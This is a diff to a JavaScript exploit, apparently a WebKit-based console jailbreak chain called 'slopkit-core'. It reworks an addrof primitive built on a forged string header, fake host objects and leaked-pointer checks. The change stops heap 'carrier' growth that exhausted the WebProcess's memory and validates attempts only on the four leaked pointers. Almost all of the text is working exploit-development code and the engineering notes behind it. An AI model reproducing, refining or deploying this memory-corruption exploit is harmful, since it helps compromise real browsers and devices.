@@ -109,11 +109,10 @@ const HX_MEM =
 
 
 // How large the carrier may grow at most. `chars` comes out of the confused
-// string, so it is a heap lottery -- measured between 924,176 and 34,478,608,
-// a factor of 37. Only the large regime needs the 96 MB; in the small one
-// 1.85 MB is enough. So the carrier starts small and grows only when
-// `sourceCovered` rejects an attempt, which keeps the largest piece of work
-// out of the window in which fakeHost's layout has to hold still.
+// string and is a heap lottery (measured between 924,176 and 34,478,608),
+// but it is no longer used to size the carrier at all: the addrof gate only
+// reads 16 chars, so the starting 400k slots (3.2 MB) is always enough. The
+// growth path below is kept for the record and is not called.
 const CARRIER_CAP = HX_MEM ? HX_MEM.slots : 12000000;
 
 let CARRIER_SLOTS = Math.min(CARRIER_CAP, 400000);
@@ -127,6 +126,10 @@ let CARRIER_BYTES = CARRIER_SLOTS * 8;
 // ordinary case light all the same.
 const CARRIER_MAX = 9000000; // 72 MB
 
+// NOTE: no longer called. The addrof gate used to grow the carrier to
+// 2*chars to "cover" the forged string length; that needed 72 MB on 14.04 and
+// OOM'd the WebProcess. The gate now judges only the four pointers it reads,
+// so the carrier stays at its starting size. Kept for the record.
 function growCarrier(minSlots) {
   const cap = Math.min(CARRIER_CAP, CARRIER_MAX);
   if (CARRIER_SLOTS >= cap) return false;
@@ -234,7 +237,7 @@ const IDENT_OFFSET = 0x20;
 const LEAK_SLOT_INDEX = 2;
 const LEAK_SLOT_OFFSET = 0x10 + 8 * LEAK_SLOT_INDEX;
 
-const REVISION = "slopkit-core-1";
+const REVISION = "slopkit-core-2";
 const attemptKey = `${REVISION}:attempts`;
 
 const burstKey = `${REVISION}:burst`;
@@ -1359,7 +1362,15 @@ function beginComposition() {
     plausibleCell(a1) &&
     plausibleCell(b1);
   const fakeChars = copiedLength >= 8 ? copiedLength - 8 : 0;
-  const sourceCovered = fakeChars * 2 <= CARRIER_BYTES;
+  // `length` comes straight out of the forged string header and is a heap
+  // lottery: measured between 924,176 and 34,478,608 (0x20df7d0 on 14.04).
+  // It says nothing about whether the addrof read worked, because only chars
+  // 7..22 are ever read -- the four pointers below. This used to be a hard
+  // gate, and satisfying it meant growing the carrier to 2*chars, i.e. 72 MB
+  // on this console, which is exactly what made the retry die with "not
+  // enough free system memory". Keep the number for the log, refuse only on
+  // the pointer evidence, and never grow the heap for a forged length.
+  const lengthCovers = fakeChars * 2 <= CARRIER_BYTES;
 
   const requiredSourceBytes = fakeChars * 2;
   const minimumSlots =
@@ -1374,20 +1385,26 @@ function beginComposition() {
   );
 
   emit("ADDROF-RETURNED", REVISION);
-  emit("ADDROF-COPY", `chars=${copiedLength}-source-covered=${sourceCovered}`);
+  emit("ADDROF-COPY", `chars=${copiedLength}-length-covers=${lengthCovers}`);
   emit(
     "ADDROF-POINTERS",
     `HOST=${hex(a0)}-TARGET=${hex(b0)}` +
       `-HOST2=${hex(a1)}-TARGET2=${hex(b1)}`,
   );
+  if (!lengthCovers) {
+    emit(
+      "ADDROF-LENGTH-NOTE",
+      `chars=${copiedLength}-need=${requiredSourceBytes}` +
+        `-have=${CARRIER_BYTES}-ignored=forged-string-length`,
+    );
+  }
 
-  if (!(repeated && distinct && plausible && sourceCovered)) {
-    if (!sourceCovered && growCarrier(minimumSlots))
-      emit("CARRIER-GROWN", `slots=${CARRIER_SLOTS}-bytes=${CARRIER_BYTES}`);
+  if (!(repeated && distinct && plausible)) {
     finishEarlySafeAttempt(
       "ADDROF-FAIL",
       `repeat=${repeated}-distinct=${distinct}` +
-        `-plausible=${plausible}-covered=${sourceCovered}-minSlots=${minimumSlots}`,
+        `-plausible=${plausible}-length-covers=${lengthCovers}` +
+        `-minSlots=${minimumSlots}`,
       "addrof-validation",
     );
     return;
